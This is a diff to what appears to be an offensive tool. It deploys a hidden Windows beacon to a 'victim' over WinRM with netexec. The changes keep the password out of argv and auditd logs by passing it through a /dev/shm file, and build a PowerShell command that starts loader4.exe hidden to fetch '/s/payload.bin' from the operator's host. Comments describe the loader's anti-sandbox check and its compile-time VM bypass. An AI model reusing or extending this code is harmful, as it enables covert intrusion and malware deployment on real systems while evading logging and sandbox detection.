@@ -30,15 +30,18 @@ Contract:
 from __future__ import annotations
 
 import argparse
+import contextlib
 import json
 import logging
 import os
+import pathlib
 import shutil
 import subprocess
 import sys
+import tempfile
 import threading
 import time
-from collections.abc import Callable
+from collections.abc import Callable, Iterator
 from datetime import UTC, datetime
 from pathlib import Path
 from typing import Any
@@ -657,7 +660,9 @@ def _handoff_credentials(payload: dict) -> tuple[str, str]:
         payload: Loaded payload mapping (sealed values allowed).
 
     Returns:
-        ``(user, password)`` or empty strings when unavailable.
+        ``(user, password)`` or empty strings when unavailable. A sealed
+        value that cannot be decrypted never degrades into the ciphertext:
+        the channel falls back to operator guidance instead.
     """
     user = str(payload.get("start_user", "") or "").strip()
     sealed = str(payload.get("start_pass", "") or "").strip()
@@ -668,10 +673,43 @@ def _handoff_credentials(payload: dict) -> tuple[str, str]:
 
         password = unseal_value(sealed)
     except Exception:
-        password = sealed
+        log.warning("handoff: start_pass could not be unsealed; refusing WinRM auth with the ciphertext")
+        return "", ""
     if not password:
         return "", ""
     return user, password
+
+
+@contextlib.contextmanager
+def _password_file(password: str) -> Iterator[str]:
+    """Expose one password to netexec through an owner-only temp file.
+
+    The child argv then carries the file path instead of the secret, so
+    ``/proc/<pid>/cmdline`` and auditd execve logs never see the password.
+
+    Args:
+        password: Plaintext password, written once to an ``0600`` file.
+
+    Yields:
+        The absolute path of the secret file; removed on exit.
+
+    Raises:
+        OSError: When no writable memory-backed directory is available.
+    """
+    shm_dir = pathlib.Path(os.path.join(os.sep, "dev", "shm"))
+    directory = shm_dir if shm_dir.is_dir() else pathlib.Path(tempfile.gettempdir())
+    fd, path_name = tempfile.mkstemp(prefix="lzhandoff_", suffix=".pw", dir=str(directory))
+    path = pathlib.Path(path_name)
+    try:
+        os.fchmod(fd, 0o600)
+        with os.fdopen(fd, "wb") as handle:
+            handle.write((password + "\n").encode("utf-8"))
+        yield str(path)
+    finally:
+        try:
+            path.unlink()
+        except OSError:
+            pass
 
 
 def _winrm_exec(target: str, user: str, password: str, command: str, timeout: int) -> tuple[bool, str]:
@@ -680,7 +718,8 @@ def _winrm_exec(target: str, user: str, password: str, command: str, timeout: in
     Args:
         target: Victim address.
         user: Local or domain username.
-        password: Plaintext password (never logged).
+        password: Plaintext password (delivered to netexec through an
+            owner-only file; never in argv or logs).
         command: Windows command line for ``-x``.
         timeout: Subprocess timeout seconds.
 
@@ -691,16 +730,17 @@ def _winrm_exec(target: str, user: str, password: str, command: str, timeout: in
     binary = next((tool for tool in _WINRM_TOOLS if shutil.which(tool)), "")
     if not binary:
         return False, ""
-    argv = [binary, "winrm", target, "-u", user, "-p", password, "-x", command]
     try:
-        from core.hardening import safe_subprocess_run
+        with _password_file(password) as password_path:
+            argv = [binary, "winrm", target, "-u", user, "-p", password_path, "-x", command]
+            from core.hardening import safe_subprocess_run
 
-        completed = safe_subprocess_run(
-            argv,
-            timeout=timeout,
-            capture_output=True,
-            reason="handoff winrm exec",
-        )
+            completed = safe_subprocess_run(
+                argv,
+                timeout=timeout,
+                capture_output=True,
+                reason="handoff winrm exec",
+            )
     except Exception as exc:
         return False, str(exc)
     output = (completed.stdout or "") + (completed.stderr or "")
@@ -760,9 +800,9 @@ def _deploy_windows_beacon_winrm(
     # loader4 main() requires argc==4|5 with SEPARATE argv entries
     # (<Host> <Port> <Resource> [FluctuationMode]); a single comma string
     # would be one argument and the loader exits after printing usage.
-    # LZ_ALLOW_VM=1 skips the BIOS sandbox check (lab VMs read VBOX/QEMU).
+    # The VM escape is compile-time (allow_vm_build); no runtime knob.
     fire = (
-        "cmd /c set LZ_ALLOW_VM=1&& powershell -nop -c \"Start-Process -FilePath "
+        "cmd /c powershell -nop -c \"Start-Process -FilePath "
         "(Resolve-Path .\\loader4.exe).Path "
         f"-ArgumentList '{lhost}','{http_port}','/s/payload.bin','2' -WindowStyle Hidden\""
     )
